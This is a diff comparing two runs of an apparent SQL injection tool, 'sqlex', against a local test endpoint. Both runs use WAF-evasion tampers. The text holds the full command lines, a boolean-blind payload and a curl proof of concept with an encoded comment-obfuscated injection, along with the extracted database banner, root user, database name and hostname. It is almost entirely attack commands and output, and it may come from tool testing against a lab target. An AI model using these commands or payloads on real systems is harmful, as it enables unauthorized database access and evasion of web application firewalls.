@@ -1,4 +1,4 @@
-$ sqlex -u 'http://127.0.0.1:8000/mysql/waf?id=1' -t B -b --flush-session --skip-waf --tamper space2comment,versionedmorekeywords --threads 8 --banner --current-db --current-user -D shop --tables
+$ sqlex -u 'http://127.0.0.1:8000/mysql/waf?id=1' -t B -b --flush-session --skip-waf --tamper space2comment,versionedmorekeywords --threads 8 --banner --current-db --current-user --hostname
 
 [INFO] tamper chain: space2comment -> versionedmorekeywords
 [INFO] testing 'GET' parameter 'id'
@@ -6,21 +6,16 @@ $ sqlex -u 'http://127.0.0.1:8000/mysql/waf?id=1' -t B -b --flush-session --skip
   Backend  : MySQL
   Technique: boolean-based blind
   Title    : AND boolean-based blind - WHERE or HAVING clause
-  Payload  :  AND 06801=6801
+  Payload  :  AND 01558=1558
   Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
 
-[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/waf?id=1%2F%2A%2A%2F%2F%2A%2150000AND%2A%2F%2F%2A%2A%2F06801%3D6801'
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/waf?id=1%2F%2A%2A%2F%2F%2A%2150000AND%2A%2F%2F%2A%2A%2F01558%3D1558'
 
 [INFO] banner: '8.4.11'
 [INFO] current user: 'root@%'
 [INFO] current database: 'shop'
-[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 2s; consider --tamper or --stealth
-[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 30s; consider --tamper or --stealth
-[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 30s; consider --tamper or --stealth
-[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 30s; consider --tamper or --stealth
-[INFO] database 'shop' tables:
-  [1] 
+[INFO] hostname: 'e8eb30d34fbf'
 
-[STATS] 204 requests in 900.0s | 35 blocked
+[STATS] 257 requests in 2.5s | 1 blocked
 
-[exit=124] [wall=900.0s]
+[exit=0] [wall=2.5s]
